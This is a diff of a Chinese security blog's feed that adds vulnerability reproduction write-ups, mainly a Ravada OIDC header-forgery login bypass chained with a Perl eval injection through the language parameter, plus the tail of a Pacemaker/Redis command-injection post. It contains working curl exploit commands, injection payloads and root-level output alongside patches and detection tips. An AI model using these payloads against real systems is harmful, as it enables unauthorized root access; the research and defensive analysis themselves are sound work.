&quot;$line&quot;</span><br><span class="line"><span class="addition">+            [[ &quot;$key&quot; =~ ^[A-Za-z_][A-Za-z0-9_]*$ ]] || continue</span></span><br><span class="line">             info[$key]=&quot;$value&quot;</span><br><span class="line">@@</span><br><span class="line"><span class="addition">+        [[ &quot;$&#123;info[loading]&#125;&quot; =~ ^[01]$ ]] || info[loading]=0</span></span><br><span class="line">         if (( info[loading] == 0 )); then</span><br></pre></td></tr></table></figure>
+<p>打上补丁的代理实测：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">fixed monitor rc=0  pwned_M1: (none)</span><br><span class="line">fixed start  rc=7  pwned_start: (none)</span><br></pre></td></tr></table></figure>
+<p>正常路径不受影响，score 照常写成 100。Redis 侧则应该在  <code>REPLICAOF</code>  /  <code>SLAVEOF</code>  解析 host 时拒绝控制字符（0x00~0x1F、0x7F）；Sentinel 里已经有同类的  <code>sentinelStringContainsControlChars</code> ，服务端的  <code>replicaofCommand</code>  还没有。</p>
+<h2 id="检测与版本对照"><a class="anchor" href="#检测与版本对照">#</a> 检测与版本对照</h2>
+<p>检测最省事的一招是找重复 key：注入行必然和 INFO 里某个真字段同名。</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">$ redis-cli -s /opt/ra-lab/run/redis.sock info | tr -d <span class="string">&#x27;\r&#x27;</span> | \</span><br><span class="line">    awk -F: <span class="string">&#x27;/^[a-z_]+:/&#123;c[$1]++; if(c[$1]&gt;1) print &quot;DUP&quot;, $1, &quot;=&quot;, substr($0, index($0,&quot;:&quot;)+1, 40)&#125;&#x27;</span></span><br><span class="line">DUP connected_clients = a[$(id&gt;/opt/ra-lab/x)]</span><br></pre></td></tr></table></figure>
+<p>另外 Redis 的日志里， <code>REPLICAOF</code>  那行会把 host 原样打出来（换行把日志也拆成两行）：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">1928998:S 31 Dec 2026 04:37:02.043 * REPLICAOF foo</span><br><span class="line">connected_clients:a[$(id&gt;/opt/ra-lab/x)]:6379 enabled (user request from &#x27;id=4 addr=/opt/ra-lab/run/redis.sock:0 ...&#x27;)</span><br></pre></td></tr></table></figure>
+<p>版本方面，我把 Debian 官方仓库里的四个 resource-agents 包逐个解包看了  <code>heartbeat/redis</code> ：</p>
+<table>
+<thead>
+<tr>
+<th>发行版</th>
+<th>resource-agents</th>
+<th><code>$(( perf_score + connected_clients ))</code>  /  <code>typeset -A info</code>  /  <code>(( info[loading] == 0 ))</code></th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>bullseye</td>
+<td>1:4.7.0-1</td>
+<td>全在（第 336 / 403 / 530 行）</td>
+</tr>
+<tr>
+<td>bookworm</td>
+<td>1:4.12.0-2</td>
+<td>全在（第 336 / 403 / 530 行）</td>
+</tr>
+<tr>
+<td>trixie</td>
+<td>1:4.16.0-3+deb13u2</td>
+<td>全在（第 335 / 402 / 529 行）</td>
+</tr>
+<tr>
+<td>sid</td>
+<td>1:4.18.0-4</td>
+<td>全在（第 335 / 402 / 529 行）</td>
+</tr>
+</tbody>
+</table>
+<p>上游 ClusterLabs/resource-agents 的 main（2026-12-28 的 a479135）里， <code>heartbeat/redis.in</code>  的第 346、413~419、432、540 行还是同一套代码；RHEL 9/10 的 resource-agents 在 Red Hat 侧标 affected、Fix deferred，bugzilla 2609109 没有补丁附件。CVE-2026-162399 于 2026-12-30 09:56 UTC 发布，CVSS 3.1 9.8（AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H）。</p>
+<h2 id="收尾几个能直接抄走的教训"><a class="anchor" href="#收尾几个能直接抄走的教训">#</a> 收尾：几个能直接抄走的教训</h2>
+<ul>
+<li>INFO 是被管理进程的「stdout」，不是可信数据。资源代理里凡是把 INFO 字段拼进  <code>$(( ))</code> 、 <code>eval</code> 、awk 单引号串的地方，都值得 grep 一遍。这个代理里还有一处  <code>port_to_redis_node $&#123;info[master_port]&#125;</code>  没加引号，虽然 master_port 被 Redis 校验成整数，但顺手加上引号不亏。</li>
+<li>bash 的算术上下文是代码求值。 <code>$(( x ))</code>  和  <code>(( a[k] ))</code>  都会展开下标里的  <code>$(...)</code> ；算数之前先  <code>[[ $v =~ ^[0-9]+$ ]]</code> ，再  <code>10#$v</code> 。</li>
+<li>解析  <code>key:value</code>  的循环要防「后行覆盖前行」。同样的注入行落在 INFO 的哪一段，决定了它能改哪些字段：这次 connected_clients 和 loading 排在 Replication 段之前，所以能盖；slave_priority 排在后面，盖不动。</li>
+<li>公告只有一句「不安全地处理 INFO」时别停在猜测上。把真实 INFO 的行号、字段顺序、score 空不空、 <code>ocf_is_ms</code>  真不真一条条跑出来，根因和利用窗口自己就浮出来了。这次从读代码到拿到 uid=0 的原始输出，一共 4 张图和一张版本对照表。</li>
+</ul>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>漏洞复现</tag>
+        <tag>CVE-2026-162399</tag>
+        <tag>Pacemaker</tag>
+        <tag>resource-agents</tag>
+        <tag>Redis</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>Pendlock 后门是怎样把样本锁死在目标主机上的</title>
     <url>/2026/12/22/pendlock-approval-gate-env-keying/</url>
     <content><![CDATA[<h2 id="被端侧拦下三次的投递过程"><a class="anchor" href="#被端侧拦下三次的投递过程">#</a> 被端侧拦下三次的投递过程</h2>
@@ -4759,6 +4895,76 @@
         <tag>CVE-2026-157311</tag>
         <tag>CVE-2026-157310</tag>
         <tag>整数溢出</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>伪造两个 OIDC 请求头登录 Ravada，再让 language 参数执行任意 Perl</title>
+    <url>/2026/12/30/ravada-login-openid-forged-headers-language-eval-rce/</url>
+    <content><![CDATA[<h2 id="伪造两个-oidc-请求头登录-ravada再让-language-参数执行任意-perl"><a class="anchor" href="#伪造两个-oidc-请求头登录-ravada再让-language-参数执行任意-perl">#</a> 伪造两个 OIDC 请求头登录 Ravada，再让 language 参数执行任意 Perl</h2>
+<p>12 月 30 日，Orange Cyberdefense 公开了 CVE-2026-162564（CVSS 3.1 9.8，CWE-95 与 CWE-290）：UPC Ravada 的 rvd_front 前端存在未授权 RCE，2.4.7 及之前受影响，2.4.8 修复。GitHub 上的 issue #2378 是 11 月 24 日提交的，里面已经有 curl 复现命令；公告正文只给了成因描述。</p>
+<p>我按 issue 的线索在本地搭了 2.4.7 和 2.4.8 两个 Docker 实例，把整条链重走了一遍，另外补测了几个 issue 没写到的条件：/frontend/openid/enabled 默认是 0，但 /login_openid 路由并不看它；auto_create_users 设成 0 时，新用户名会被拒，已存在的用户名照样能拿到会话；OIDC_CLAIM_exp 这个头传与不传、传什么值，结果也不同。下面按 2.4.7 的源码讲。</p>
+<a id="more"></a>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798664281215-98sk1-fig1_chain.png?v=9" alt="图1：两个请求头加一个 language 参数的完整链" /></p>
+<h2 id="login_openid-只认两个头"><a class="anchor" href="#login_openid-只认两个头">#</a> /login_openid 只认两个头</h2>
+<p>问题出在 script/rvd_front 第 307 行的路由：</p>
+<figure class="highlight perl"><table><tr><td class="code"><pre><span class="line">any <span class="string">&#x27;/login_openid&#x27;</span> =&gt; <span class="function"><span class="keyword">sub</span>($<span class="title">c</span>) </span>&#123;</span><br><span class="line">    <span class="keyword">my</span> %header;</span><br><span class="line">    <span class="keyword">for</span> <span class="keyword">my</span> $name (@&#123;$c-&gt;req-&gt;headers-&gt;names&#125;) &#123;</span><br><span class="line">        $header&#123;$name&#125; = $c-&gt;req-&gt;headers-&gt;header($name)</span><br><span class="line">        <span class="keyword">if</span> $name =~ <span class="regexp">/OIDC/</span>;</span><br><span class="line">    &#125;</span><br><span class="line"></span><br><span class="line">    <span class="keyword">my</span> $auth_ok;</span><br><span class="line">    <span class="keyword">my</span> $username_oidc = $header<span class="string">&#123;OIDC_CLAIM_preferred_username&#125;</span>;</span><br><span class="line">    <span class="keyword">if</span> ($username_oidc) &#123;</span><br><span class="line">        $c-&gt;session(<span class="string">&#x27;logoutURL&#x27;</span> =&gt; $RAVADA-&gt;setting(<span class="string">&#x27;/frontend/openid/logout_url&#x27;</span>));</span><br><span class="line">        <span class="keyword">my</span> $oidc_at_hash = $header<span class="string">&#123;OIDC_CLAIM_at_hash&#125;</span>;</span><br><span class="line">        <span class="keyword">if</span> (!$oidc_at_hash) &#123;</span><br><span class="line">            <span class="keyword">warn</span> <span class="string">&quot;Error: no OIDC_CLAIM_at_hash in header &quot;</span>.join(<span class="string">&quot; &quot;</span>,%header);</span><br><span class="line">            <span class="keyword">return</span> access_denied($c);</span><br><span class="line">        &#125;</span><br><span class="line">        $c-&gt;session(<span class="string">&#x27;oidc_at_hash&#x27;</span> =&gt; $oidc_at_hash);</span><br><span class="line">        <span class="keyword">eval</span> &#123;</span><br><span class="line">        $auth_ok = Ravada::Auth::OpenID::login_external($username_oidc, \%header);</span><br><span class="line">        &#125;;</span><br><span class="line">        <span class="keyword">warn</span> $@ <span class="keyword">if</span> $@;</span><br><span class="line">    &#125;</span><br><span class="line">    <span class="keyword">my</span> $error = ($@ <span class="keyword">or</span> <span class="string">&#x27;&#x27;</span>);</span><br><span class="line">    <span class="keyword">if</span> (!$username_oidc || !$auth_ok) &#123;</span><br><span class="line">        <span class="keyword">if</span> ( $CONFIG_FRONT-&gt;&#123;log&#125;-&gt;&#123;log&#125; ) &#123;</span><br><span class="line">            app-&gt;<span class="keyword">log</span>-&gt;error(<span class="string">&quot;Access denied with openid from &quot;</span>._remote_ip($c));</span><br><span class="line">            app-&gt;<span class="keyword">log</span>-&gt;error(<span class="string">&quot;Access denied error: &quot;</span>.($error <span class="keyword">or</span> <span class="string">&#x27;unknown&#x27;</span>)._remote_ip($c));</span><br><span class="line">        &#125;</span><br><span class="line">        <span class="keyword">return</span> access_denied($c,<span class="string">&quot;Access denied: user not found or insufficient permissions.&quot;</span>);</span><br><span class="line">    &#125;</span><br><span class="line">    $c-&gt;session(<span class="string">&#x27;logoutURL&#x27;</span> =&gt; $RAVADA-&gt;setting(<span class="string">&#x27;/frontend/openid/logout_url&#x27;</span>));</span><br><span class="line">    $c-&gt;session(<span class="string">&#x27;OIDC_CLAIM_at_hash&#x27;</span> =&gt; $header&#123;<span class="string">&#x27;OIDC_CLAIM_at_hash&#x27;</span>&#125;);</span><br><span class="line"></span><br><span class="line">    _login_ok($c, $auth_ok);</span><br><span class="line">&#125;;</span><br></pre></td></tr></table></figure>
+<p>所有名字里带 OIDC 的请求头都被收进 % header，用户名直接取 OIDC_CLAIM_preferred_username；只要 OIDC_CLAIM_at_hash 非空就往下走。没有 token 解析，没有验签，也没有和任何 OIDC 提供方通信。</p>
+<p>接下来 login_external（lib/Ravada/Auth/OpenID.pm 第 62 行）只做一件事：</p>
+<figure class="highlight perl"><table><tr><td class="code"><pre><span class="line"><span class="function"><span class="keyword">sub</span> <span class="title">login_external</span>($<span class="title">name</span>, $<span class="title">header</span>) </span>&#123;</span><br><span class="line"></span><br><span class="line">    <span class="keyword">for</span> <span class="keyword">my</span> $field (<span class="string">qw(OIDC_CLAIM_exp OIDC_access_token_expires)</span>) &#123;</span><br><span class="line">        <span class="keyword">if</span> ( <span class="keyword">exists</span> $header-&gt;&#123;$field&#125; &amp;&amp; <span class="keyword">defined</span> $header-&gt;&#123;$field&#125; &amp;&amp; $header-&gt;&#123;$field&#125; &lt; <span class="keyword">time</span>() ) &#123;</span><br><span class="line">            <span class="keyword">warn</span> <span class="keyword">localtime</span>($header-&gt;&#123;$field&#125;).<span class="string">&quot; $field expired \n&quot;</span>;</span><br><span class="line">            <span class="keyword">return</span> <span class="number">0</span>;</span><br><span class="line">        &#125;</span><br><span class="line">    &#125;</span><br><span class="line"></span><br><span class="line">    <span class="keyword">my</span> $self = Ravada::Auth::OpenID-&gt;new(<span class="string">name =&gt;</span> $name);</span><br><span class="line">    <span class="keyword">return</span> <span class="keyword">if</span> !$self-&gt;_check_user_profile();</span><br><span class="line">    <span class="keyword">return</span> $self;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p>两个过期头里任意一个小于当前时间就返回 0；两个都不传，循环体一次都不进，直接通过。再往后 _check_user_profile：用户名已存在就把 external_auth 改成 openid；不存在则看 /frontend/auto_create_users（<span class="exturl" data-url="aHR0cDovL1JhdmFkYS5wbQ==">Ravada.pm</span> 第 2872 行，默认 1），为真就 add_user 建一个 is_external=1 的号。最后 _login_ok 发会话，302 回首页。</p>
+<p>这个路由能免登录访问，是因为 before 钩子里放行公开路径的正则（第 237 行）：</p>
+<figure class="highlight perl"><table><tr><td class="code"><pre><span class="line"><span class="keyword">return</span> <span class="keyword">if</span> $url =~ <span class="keyword">m</span>&#123;^<span class="regexp">/(anonymous_logout|login|logout|requirements|robots.txt|favicon.ico|status\.)&#125;;</span></span><br></pre></td></tr></table></figure>
+<p>它没有锚定结尾，/login_openid 以 /login 开头，自然落在白名单里。</p>
+<p>靶场里的实际请求（2.4.7）：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">$ curl -s -D - -o /dev/null -c jar \</span><br><span class="line">    -H &#x27;OIDC_CLAIM_preferred_username: ravatest&#x27; \</span><br><span class="line">    -H &#x27;OIDC_CLAIM_at_hash: x&#x27; \</span><br><span class="line">    http://127.0.0.1:3000/login_openid</span><br><span class="line">HTTP/1.1 302 Found</span><br><span class="line">Location: /</span><br><span class="line">Set-Cookie: ***</span><br></pre></td></tr></table></figure>
+<h2 id="开启条件和几条边界"><a class="anchor" href="#开启条件和几条边界">#</a> 开启条件和几条边界</h2>
+<ul>
+<li>openid 开关：settings 表里 /frontend/openid/enabled 默认 0。它只在登录页模板里用到（start.html.ep 拿 openid_available 决定显不显示「Login Single Sign On」按钮，值在 rvd_front 第 3755 行读出来），/login_openid 路由完全不看它。靶场里这个值是 0，上面的 302 照样成立。</li>
+<li>auto_create_users=0：新用户名返回 403 access_denied；已存在的用户名（ravatest 或任意管理员账号）照样 302，会话发出来，_check_user_profile 会把该用户的 external_auth 写成 openid。关了自动建号只堵住新号，堵不住账号接管。</li>
+<li>at_hash：只带 OIDC_CLAIM_preferred_username 不带 at_hash 返回 403 access_denied；只带 at_hash 没有用户名同样 403。</li>
+<li>过期头：OIDC_CLAIM_exp: 9999999999 返回 302；OIDC_CLAIM_exp: 1 返回 403；OIDC_CLAIM_exp: abc 也返回 403（非数字在 Perl 比较里当 0，0 &lt;time () 成立）。</li>
+</ul>
+<h2 id="language-参数怎么走到-eval"><a class="anchor" href="#language-参数怎么走到-eval">#</a> language 参数怎么走到 eval</h2>
+<p>拿到会话以后，改语言的接口是 /user_settings（第 3343 行）：</p>
+<figure class="highlight perl"><table><tr><td class="code"><pre><span class="line"><span class="keyword">if</span> ($c-&gt;param(<span class="string">&#x27;language&#x27;</span>)) &#123;</span><br><span class="line">    $USER-&gt;language($c-&gt;param(<span class="string">&#x27;language&#x27;</span>));</span><br><span class="line">    $changed_lang = $c-&gt;param(<span class="string">&#x27;language&#x27;</span>);</span><br><span class="line">    Ravada::Request-&gt;post_login(</span><br><span class="line">            <span class="string">user =&gt;</span> $USER-&gt;name</span><br><span class="line">        , <span class="string">locale =&gt;</span> $changed_lang);</span><br><span class="line">    _logged_in($c);</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p><span class="katex"><span class="katex-mathml"><math xmlns="http://www.w3.org/1998/Math/MathML"><semantics><mrow><mi>U</mi><mi>S</mi><mi>E</mi><mi>R</mi><mo>−</mo><mo>&gt;</mo><mi>l</mi><mi>a</mi><mi>n</mi><mi>g</mi><mi>u</mi><mi>a</mi><mi>g</mi><mi>e</mi><mtext>就是一条</mtext><mi>U</mi><mi>P</mi><mi>D</mi><mi>A</mi><mi>T</mi><mi>E</mi><mi>u</mi><mi>s</mi><mi>e</mi><mi>r</mi><mi>s</mi><mi>S</mi><mi>E</mi><mi>T</mi><mi>l</mi><mi>a</mi><mi>n</mi><mi>g</mi><mi>u</mi><mi>a</mi><mi>g</mi><mi>e</mi><mo>=</mo><mo stretchy="false">?</mo><mtext>，列类型</mtext><mi>c</mi><mi>h</mi><mi>a</mi><mi>r</mi><mo stretchy="false">(</mo><mn>40</mn><mo stretchy="false">)</mo><mtext>（</mtext><mi>R</mi><mi>a</mi><mi>v</mi><mi>a</mi><mi>d</mi><mi>a</mi><mi mathvariant="normal">.</mi><mi>p</mi><mi>m</mi><mtext>第</mtext><mn>3078</mn><mtext>行把</mtext><mi>u</mi><mi>s</mi><mi>e</mi><mi>r</mi><mi>s</mi><mi mathvariant="normal">.</mi><mi>l</mi><mi>a</mi><mi>n</mi><mi>g</mi><mi>u</mi><mi>a</mi><mi>g</mi><mi>e</mi><mtext>从</mtext><mi>c</mi><mi>h</mi><mi>a</mi><mi>r</mi><mo stretchy="false">(</mo><mn>3</mn><mo stretchy="false">)</mo><mtext>升到</mtext><mi>c</mi><mi>h</mi><mi>a</mi><mi>r</mi><mo stretchy="false">(</mo><mn>40</mn><mo stretchy="false">)</mo><mtext>）。存完马上</mtext><msub><mtext>调</mtext><mi>l</mi></msub><mi>o</mi><mi>g</mi><mi>g</mi><mi>e</mi><msub><mi>d</mi><mi>i</mi></msub><mi>n</mi><mo stretchy="false">(</mo></mrow><annotation encoding="application/x-tex">USER-&gt;language 就是一条 UPDATE users SET language=?，列类型 char(40)（Ravada.pm 第 3078 行把 users.language 从 char(3) 升到 char(40)）。存完马上调 _logged_in(</annotation></semantics></math></span><span class="katex-html" aria-hidden="true"><span class="base"><span class="strut" style="height:0.76666em;vertical-align:-0.08333em;"></span><span class="mord mathdefault" style="margin-right:0.10903em;">U</span><span class="mord mathdefault" style="margin-right:0.05764em;">S</span><span class="mord mathdefault" style="margin-right:0.05764em;">E</span><span class="mord mathdefault" style="margin-right:0.00773em;">R</span><span class="mord">−</span><span class="mspace" style="margin-right:0.2777777777777778em;"></span><span class="mrel">&gt;</span><span class="mspace" style="margin-right:0.2777777777777778em;"></span></span><span class="base"><span class="strut" style="height:0.8888799999999999em;vertical-align:-0.19444em;"></span><span class="mord mathdefault" style="margin-right:0.01968em;">l</span><span class="mord mathdefault">a</span><span class="mord mathdefault">n</span><span class="mord mathdefault" style="margin-right:0.03588em;">g</span><span class="mord mathdefault">u</span><span class="mord mathdefault">a</span><span class="mord mathdefault" style="margin-right:0.03588em;">g</span><span class="mord mathdefault">e</span><span class="mord cjk_fallback">就</span><span class="mord cjk_fallback">是</span><span class="mord cjk_fallback">一</span><span class="mord cjk_fallback">条</span><span class="mord mathdefault" style="margin-right:0.10903em;">U</span><span class="mord mathdefault" style="margin-right:0.13889em;">P</span><span class="mord mathdefault" style="margin-right:0.02778em;">D</span><span class="mord mathdefault">A</span><span class="mord mathdefault" style="margin-right:0.13889em;">T</span><span class="mord mathdefault" style="margin-right:0.05764em;">E</span><span class="mord mathdefault">u</span><span class="mord mathdefault">s</span><span class="mord mathdefault">e</span><span class="mord mathdefault" style="margin-right:0.02778em;">r</span><span class="mord mathdefault">s</span><span class="mord mathdefault" style="margin-right:0.05764em;">S</span><span class="mord mathdefault" style="margin-right:0.05764em;">E</span><span class="mord mathdefault" style="margin-right:0.13889em;">T</span><span class="mord mathdefault" style="margin-right:0.01968em;">l</span><span class="mord mathdefault">a</span><span class="mord mathdefault">n</span><span class="mord mathdefault" style="margin-right:0.03588em;">g</span><span class="mord mathdefault">u</span><span class="mord mathdefault">a</span><span class="mord mathdefault" style="margin-right:0.03588em;">g</span><span class="mord mathdefault">e</span><span class="mspace" style="margin-right:0.2777777777777778em;"></span><span class="mrel">=</span></span><span class="base"><span class="strut" style="height:1em;vertical-align:-0.25em;"></span><span class="mclose">?</span><span class="mord cjk_fallback">，</span><span class="mord cjk_fallback">列</span><span class="mord cjk_fallback">类</span><span class="mord cjk_fallback">型</span><span class="mord mathdefault">c</span><span class="mord mathdefault">h</span><span class="mord mathdefault">a</span><span class="mord mathdefault" style="margin-right:0.02778em;">r</span><span class="mopen">(</span><span class="mord">4</span><span class="mord">0</span><span class="mclose">)</span><span class="mord cjk_fallback">（</span><span class="mord mathdefault" style="margin-right:0.00773em;">R</span><span class="mord mathdefault">a</span><span class="mord mathdefault" style="margin-right:0.03588em;">v</span><span class="mord mathdefault">a</span><span class="mord mathdefault">d</span><span class="mord mathdefault">a</span><span class="mord">.</span><span class="mord mathdefault">p</span><span class="mord mathdefault">m</span><span class="mord cjk_fallback">第</span><span class="mord">3</span><span class="mord">0</span><span class="mord">7</span><span class="mord">8</span><span class="mord cjk_fallback">行</span><span class="mord cjk_fallback">把</span><span class="mord mathdefault">u</span><span class="mord mathdefault">s</span><span class="mord mathdefault">e</span><span class="mord mathdefault" style="margin-right:0.02778em;">r</span><span class="mord mathdefault">s</span><span class="mord">.</span><span class="mord mathdefault" style="margin-right:0.01968em;">l</span><span class="mord mathdefault">a</span><span class="mord mathdefault">n</span><span class="mord mathdefault" style="margin-right:0.03588em;">g</span><span class="mord mathdefault">u</span><span class="mord mathdefault">a</span><span class="mord mathdefault" style="margin-right:0.03588em;">g</span><span class="mord mathdefault">e</span><span class="mord cjk_fallback">从</span><span class="mord mathdefault">c</span><span class="mord mathdefault">h</span><span class="mord mathdefault">a</span><span class="mord mathdefault" style="margin-right:0.02778em;">r</span><span class="mopen">(</span><span class="mord">3</span><span class="mclose">)</span><span class="mord cjk_fallback">升</span><span class="mord cjk_fallback">到</span><span class="mord mathdefault">c</span><span class="mord mathdefault">h</span><span class="mord mathdefault">a</span><span class="mord mathdefault" style="margin-right:0.02778em;">r</span><span class="mopen">(</span><span class="mord">4</span><span class="mord">0</span><span class="mclose">)</span><span class="mord cjk_fallback">）</span><span class="mord cjk_fallback">。</span><span class="mord cjk_fallback">存</span><span class="mord cjk_fallback">完</span><span class="mord cjk_fallback">马</span><span class="mord cjk_fallback">上</span><span class="mord"><span class="mord cjk_fallback">调</span><span class="msupsub"><span class="vlist-t vlist-t2"><span class="vlist-r"><span class="vlist" style="height:0.33610799999999996em;"><span style="top:-2.5500000000000003em;margin-left:0em;margin-right:0.05em;"><span class="pstrut" style="height:2.7em;"></span><span class="sizing reset-size6 size3 mtight"><span class="mord mathdefault mtight" style="margin-right:0.01968em;">l</span></span></span></span><span class="vlist-s">​</span></span><span class="vlist-r"><span class="vlist" style="height:0.15em;"><span></span></span></span></span></span></span><span class="mord mathdefault">o</span><span class="mord mathdefault" style="margin-right:0.03588em;">g</span><span class="mord mathdefault" style="margin-right:0.03588em;">g</span><span class="mord mathdefault">e</span><span class="mord"><span class="mord mathdefault">d</span><span class="msupsub"><span class="vlist-t vlist-t2"><span class="vlist-r"><span class="vlist" style="height:0.31166399999999994em;"><span style="top:-2.5500000000000003em;margin-left:0em;margin-right:0.05em;"><span class="pstrut" style="height:2.7em;"></span><span class="sizing reset-size6 size3 mtight"><span class="mord mathdefault mtight">i</span></span></span></span><span class="vlist-s">​</span></span><span class="vlist-r"><span class="vlist" style="height:0.15em;"><span></span></span></span></span></span></span><span class="mord mathdefault">n</span><span class="mopen">(</span></span></span></span>c)，而 _logged_in 在第 3662 行把值塞给 Mojolicious 的 languages 助手：</p>
+<figure class="highlight perl"><table><tr><td class="code"><pre><span class="line">$c-&gt;languages($USER-&gt;language) <span class="keyword">if</span> $USER-&gt;language();</span><br></pre></td></tr></table></figure>
+<p>会话里只存了一个用户名（_login_ok 里的 $c-&gt;session ('login' =&gt; $login)）。之后每个请求进 _logged_in，用这个名字重新构造 Ravada::Auth::SQL 对象，读回 language 列，再交给 languages 助手。</p>
+<p>这个助手来自 Mojolicious::Plugin::I18N 1.6（2015 年的最后一版）。_load_module 里是这么拼的：</p>
+<figure class="highlight perl"><table><tr><td class="code"><pre><span class="line"><span class="function"><span class="keyword">sub</span> _<span class="title">load_module</span> </span>&#123;</span><br><span class="line">	<span class="keyword">my</span> $self = <span class="keyword">shift</span>;</span><br><span class="line"></span><br><span class="line">	<span class="keyword">my</span>($namespace, $lang) = @_;</span><br><span class="line">	<span class="keyword">return</span> <span class="keyword">unless</span> $namespace &amp;&amp; $lang;</span><br><span class="line"></span><br><span class="line">	<span class="comment"># lang such as en-us</span></span><br><span class="line">	$lang =~ <span class="regexp">s/-/_/g</span>;</span><br><span class="line"></span><br><span class="line">	<span class="keyword">unless</span> ($namespace-&gt;can(<span class="string">&#x27;new&#x27;</span>)) &#123;</span><br><span class="line">		DEBUG &amp;&amp; <span class="keyword">warn</span>(<span class="string">&quot;Load default namespace $namespace&quot;</span>);</span><br><span class="line"></span><br><span class="line">		(<span class="keyword">my</span> $file = $namespace) =~ <span class="keyword">s</span>&#123;::|<span class="string">&#x27;&#125;&#123;/&#125;g;</span></span><br><span class="line"><span class="string">		eval qq(require &quot;$file.pm&quot;);</span></span><br><span class="line"><span class="string"></span></span><br><span class="line"><span class="string">		if ($@) &#123;</span></span><br><span class="line"><span class="string">			DEBUG &amp;&amp; warn(&quot;Create default namespace $namespace&quot;);</span></span><br><span class="line"><span class="string"></span></span><br><span class="line"><span class="string">			eval &quot;package $namespace; use base &#x27;</span>Locale::Maketext<span class="string">&#x27;; 1;&quot;;</span></span><br><span class="line"><span class="string">			die qq/Couldn&#x27;</span>t initialize I18N default class <span class="string">&quot;$namespace&quot;</span>: $@/ <span class="keyword">if</span> $@;</span><br><span class="line">		&#125;</span><br><span class="line">	&#125;</span><br><span class="line"></span><br><span class="line">	<span class="keyword">for</span> ($self-&gt;&#123;default&#125;, $lang) &#123;</span><br><span class="line">		<span class="keyword">my</span> $module = <span class="string">&quot;<span class="subst">$&#123;namespace&#125;</span>::$_&quot;</span>;</span><br><span class="line">		<span class="keyword">unless</span> ($module-&gt;can(<span class="string">&#x27;new&#x27;</span>)) &#123;</span><br><span class="line">			DEBUG &amp;&amp; <span class="keyword">warn</span>(<span class="string">&quot;Load the I18N class $module&quot;</span>);</span><br><span class="line"></span><br><span class="line">			(<span class="keyword">my</span> $file = $module) =~ <span class="keyword">s</span>&#123;::|<span class="string">&#x27;&#125;&#123;/&#125;g;</span></span><br><span class="line"><span class="string">			eval qq(require &quot;$file.pm&quot;);</span></span><br></pre></td></tr></table></figure>
+<p>namespace 是 rvd_front 里的 Ravada::I18N。把 payload 代进去，$file 变成  <code>Ravada/I18N/x&quot; . system(&quot;id &gt; /tmp/rvdo&quot;) . &quot;</code> ，eval 执行的字符串就是：</p>
+<figure class="highlight perl"><table><tr><td class="code"><pre><span class="line"><span class="keyword">require</span> <span class="string">&quot;Ravada/I18N/x&quot;</span> . <span class="keyword">system</span>(<span class="string">&quot;id &gt; /tmp/rvdo&quot;</span>) . <span class="string">&quot;.pm&quot;</span>;</span><br></pre></td></tr></table></figure>
+<p>双引号提前闭合了 require 的字符串参数，后面接上合法的 Perl 拼接表达式，system () 先执行，require 找不到文件才 die。</p>
+<p>_logged_in 在 before 钩子里每个请求都会跑，payload 不需要等下一次请求：user_settings 自己在末尾再调一次 _logged_in ($c)，eval 在同一个请求里就执行了。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798664286086-h7ssb-fig2_eval.png?v=9" alt="图2：language 的值是怎么进到 eval 字符串里的" /></p>
+<p>靶场里同一个请求（2.4.7，payload 33 个字符，char (40) 刚好放得下）：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">$ curl -s -b jar --get \</span><br><span class="line">    --data-urlencode &#x27;language=x&quot; . system(&quot;id &gt; /tmp/rvdo&quot;) . &quot;&#x27; \</span><br><span class="line">    http://127.0.0.1:3000/user_settings</span><br><span class="line">（HTTP 200，13016 字节）</span><br><span class="line"></span><br><span class="line">$ cat /tmp/rvdo</span><br><span class="line">uid=0(root) gid=0(root) groups=0(root)</span><br></pre></td></tr></table></figure>
+<p>users 表里 language 列存的就是这条 payload，external_auth 是 openid。payload 只要存进去，之后每个带这个会话的请求都会在 _logged_in 里再触发一次 eval，直到 language 被改回去。</p>
+<p>payload 的构造有两个小限制：单引号会被 s<ruby>::<rp>(</rp><rt>'</rt><rp>)</rp></ruby> g 换成斜杠，连字符会被 s/-/_/g 换掉，所以只能用双引号闭合字符串，值里也别带 -。33 个字符在 char (40) 里放得下。</p>
+<h2 id="248-改了什么"><a class="anchor" href="#248-改了什么">#</a> 2.4.8 改了什么</h2>
+<p>修复在 11 月 27 日的 a9c8cee9 和 12 月 1 日的 0b35da1b（「Fix OIDC (#2379)」，提交信息里引用 issue #2378）里，随 12 月 30 日的 v2.4.8 发布。</p>
+<p>/login_openid 先调 _verify_oidc：从 OIDC_access_token 头取 JWT，用 /frontend/openid/provider 指向的 JWKS 验签（Crypt::JWT 的 decode_jwt，verify_exp），再比对 iss 与 provider 的 issuer、aud/client_id/azp 是否等于 client_id，最后要求 JWT 里的 preferred_username 和头里的值一致。任何一步不过都返回 401 Token invalid。同样的两条头打过去，2.4.8 回的就是这个 401，没有会话。</p>
+<p>login_external 也改成：OIDC_CLAIM_exp 和 OIDC_access_token_expires 里至少要有一个是纯数字且没过期，否则返回 0。</p>
+<p>user_settings 的 language 加了 <em>valid_language：值必须匹配 \A [a-zA-Z</em>-]+\Z，并且存在于 _languages () 的白名单（en、es、ca、zh_CN 这些），否则 400 Access denied。</p>
+<figure class="highlight perl"><table><tr><td class="code"><pre><span class="line"><span class="keyword">my</span> $preferred_username = _verify_oidc($c,\%header);</span><br><span class="line"></span><br><span class="line"><span class="keyword">return</span> $c-&gt;render(<span class="string">status =&gt;</span> <span class="number">401</span>, <span class="string">text =&gt;</span> <span class="string">&quot;Token invalid&quot;</span>)</span><br><span class="line"><span class="keyword">if</span> !$preferred_username || $username_oidc <span class="keyword">ne</span> $preferred_username;</span><br></pre></td></tr></table></figure>
